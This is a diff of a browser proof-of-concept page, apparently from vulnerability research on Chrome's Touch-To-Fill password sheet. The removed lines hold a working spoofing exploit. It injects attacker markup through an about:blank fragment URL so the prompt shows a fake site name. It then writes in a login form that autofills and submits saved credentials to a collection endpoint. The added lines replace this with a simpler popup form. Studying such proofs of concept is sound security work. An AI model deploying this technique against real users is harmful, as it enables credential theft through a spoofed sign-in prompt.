@@ -1,60 +1,34 @@
-<!doctype html>
-<!--
-  Attacker page. Host it on any https origin Chrome will offer a saved
-  credential for (exact match, PSL sibling such as evil.<site> vs
-  login.<site>, or affiliated realm).
 
-  ?as=<text>  host name to paint into the Touch-To-Fill sheet
-              (default: login.a.test)
-  &big=1      make the password field fill the frame
--->
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>poc</title>
-<body style="margin:0">
+<!DOCTYPE html>
+<button onclick="spoof()">Open PoC</button>
+
 <script>
-const PARAMS = new URLSearchParams(location.search);
-const SPOOF = PARAMS.get('as') || 'login.a.test';
-// ?big=1 lets the password field fill the frame (easy target for `adb shell input tap`).
-const BIG = PARAMS.has('big');
+function spoof() {
+  const w = window.open("about:blank");
 
-// Attacker-chosen markup. It travels in the fragment of the subframe's
-// about:blank URL, which is what the browser process keeps as the frame's
-// "last committed URL" and what the Touch-To-Fill sheet prints (through
-// Html.fromHtml) as the site the user is about to sign in to.
-const MARKUP = '<br><font color="#1a73e8"><big><b>' + SPOOF + '</b></big></font>';
+  if (!w) return;
 
-// Username + password + submit button => qualifies for Touch-To-Fill
-// auto-submission (Chrome simulates Enter in the password field after filling).
-// "/echo" stands in for the attacker's collection endpoint.
-const FORM =
-    '<body style="margin:0"><form id="f" action="/echo" method="POST">' +
-    '<input id="u" name="u" autocomplete="username" placeholder="user" ' +
-    'style="display:block;width:90%;height:48px;font-size:18px">' +
-    '<input id="p" name="p" type="password" autocomplete="current-password" ' +
-    'placeholder="Tap to sign in" ' +
-    'style="display:block;width:90%;height:' + (BIG ? '85vh' : '48px') +
-    ';font-size:18px">' +
-    '<input type="submit" value="Sign in">' +
-    '</form>';
+  const form = `
+    <!DOCTYPE html>
+    <title>Touch To Fill PoC</title>
+    <body style="margin:20px">
+      <form>
+        <input name="username"
+          autocomplete="username"
+          placeholder="user">
 
-const f = document.createElement('iframe');
-f.id = 'frame';
-f.src = 'about:blank#' + MARKUP;
-f.style = 'position:absolute;left:0;top:0;width:100%;border:0;height:' +
-    (BIG ? '100%' : '200px');
-document.body.appendChild(f);
+        <input name="password"
+          type="password"
+          autocomplete="current-password"
+          placeholder="Password">
 
-(function inject() {
-  // Wait until the about:blank#<markup> URL is the child's committed URL.
-  if (!f.contentWindow.location.hash) return setTimeout(inject, 0);
-  const d = f.contentWindow.document;
-  // Parent-driven document.open(): Blink switches the child document's URL to
-  // the parent's https URL (so the renderer-side password manager accepts the
-  // frame), while the browser process deliberately keeps
-  // last_committed_url_ == about:blank#<markup>.
-  d.open();
-  d.write(FORM);
-  d.close();
-  window.pocReady = true;
-})();
+        <button type="submit">Sign in</button>
+      </form>
+    </body>
+  `;
+
+  w.document.open();
+  w.document.write(form);
+  w.document.close();
+}
 </script>
